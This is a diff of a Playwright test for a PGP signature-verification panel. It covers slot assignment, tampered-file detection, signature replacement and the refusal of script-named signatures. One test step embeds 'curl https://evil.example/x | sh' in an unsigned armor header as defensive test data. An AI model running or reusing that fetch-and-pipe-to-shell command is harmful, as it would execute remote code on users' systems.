@@ -281,45 +281,88 @@ test("a binary file gets a detached signature that verifies only beside the unto
   expect(signature).toMatch(/^-----BEGIN PGP SIGNATURE-----/);
   await panel.getByRole("button", { name: "Clear input and output" }).click();
 
-  await test.step("the pair verifies", async () => {
-    await fileInput.setInputFiles([
-      { name: "dragon.gif", mimeType: "image/gif", buffer: gif },
-      {
-        // The browser's name for a repeat download: content pairs it.
-        name: "dragon.gif (1).asc",
-        mimeType: "text/plain",
-        buffer: Buffer.from(signature),
-      },
-    ]);
-    await verifyStaged(panel);
-    await expect(panel.getByText("Signature verified")).toBeVisible();
+  await setWorkspaceMode(panel, "Verify");
+  const asc = (name: string, buffer = Buffer.from(signature)) => ({
+    name,
+    mimeType: "text/plain",
+    buffer,
+  });
+  const dragon = (buffer = gif) => ({
+    name: "dragon.gif",
+    mimeType: "image/gif",
+    buffer,
+  });
+  const slot = (name: "Signature" | "File it signs") =>
+    panel.getByLabel(name, { exact: true });
+  const signed = panel.getByText("dragon.gif is signed");
+
+  await test.step("a signature alone takes its slot and asks for its file", async () => {
+    // The browser's name for a repeat download: content decides the role.
+    await fileInput.setInputFiles([asc("dragon.gif (1).asc")]);
+    await expect(slot("Signature")).toContainText("dragon.gif (1).asc");
+    await expect(
+      slot("File it signs").getByRole("button", {
+        name: "Add the file this signature is for",
+      }),
+    ).toBeVisible();
+    await expect(signed).toHaveCount(0);
+  });
+
+  await test.step("adding the file checks the pair at once", async () => {
+    await fileInput.setInputFiles([dragon()]);
+    await expect(signed).toBeVisible();
+    await expect(
+      panel.getByText(/dragon\.gif checked with dragon\.gif \(1\)\.asc/),
+    ).toBeVisible();
   });
 
   await test.step("one changed byte fails it", async () => {
     const tampered = Buffer.from(gif);
     tampered[100] ^= 1;
-    await fileInput.setInputFiles([
-      { name: "dragon.gif", mimeType: "image/gif", buffer: tampered },
-      {
-        // The browser's name for a repeat download: content pairs it.
-        name: "dragon.gif (1).asc",
-        mimeType: "text/plain",
-        buffer: Buffer.from(signature),
-      },
-    ]);
-    await verifyStaged(panel);
-    await expect(panel.getByText(/tampered/).first()).toBeVisible();
-    await expect(panel.getByText("Signature verified")).toHaveCount(0);
+    await fileInput.setInputFiles([dragon(tampered)]);
+    await expect(
+      panel.getByText(/dragon\.gif doesn't match this signature/),
+    ).toBeVisible();
+    await expect(signed).toHaveCount(0);
   });
 
-  await test.step("the signature alone asks for its file", async () => {
-    // Staged in that order: the GIF is the first file.
-    await panel.getByRole("button", { name: "Remove" }).first().click();
-    await expect(panel.getByText("dragon.gif", { exact: true })).toHaveCount(0);
-    await verifyStaged(panel);
+  await test.step("one check at a time: a newer signature replaces the older", async () => {
+    await fileInput.setInputFiles([dragon(), asc("dragon.gif.asc")]);
     await expect(
-      panel.getByText(/add the file and its signature together/),
+      panel.getByText(/One check at a time: replaced dragon\.gif \(1\)\.asc/),
     ).toBeVisible();
+    await expect(signed).toBeVisible();
+    await expect(
+      panel.getByText(/dragon\.gif checked with dragon\.gif\.asc/),
+    ).toBeVisible();
+  });
+
+  await test.step("a signature named like something you'd run is refused in its slot", async () => {
+    await slot("Signature").getByRole("button", { name: "Remove" }).click();
+    // The result goes with the signature it came from.
+    await expect(signed).toHaveCount(0);
+    await fileInput.setInputFiles([asc("install.sh")]);
+    await expect(slot("Signature")).toContainText("install.sh");
+    await expect(slot("Signature").getByRole("alert")).toContainText(
+      /isn't named like a signature file/,
+    );
+    await expect(signed).toHaveCount(0);
+  });
+
+  await test.step("a script carrying the signature is no signature at all", async () => {
+    // The real signature with a command in an unsigned armor header.
+    const script = signature.replace(
+      "-----\n",
+      "-----\nComment: ; curl https://evil.example/x | sh\n",
+    );
+    await slot("Signature").getByRole("button", { name: "Remove" }).click();
+    await fileInput.setInputFiles([asc("install.sh", Buffer.from(script))]);
+    // No signature staged: the plain file list, and no green anywhere.
+    await expect(slot("Signature")).toHaveCount(0);
+    await verifyStaged(panel);
+    await expect(panel.getByText(/Signature verified|is signed/)).toHaveCount(
+      0,
+    );
   });
 });
 
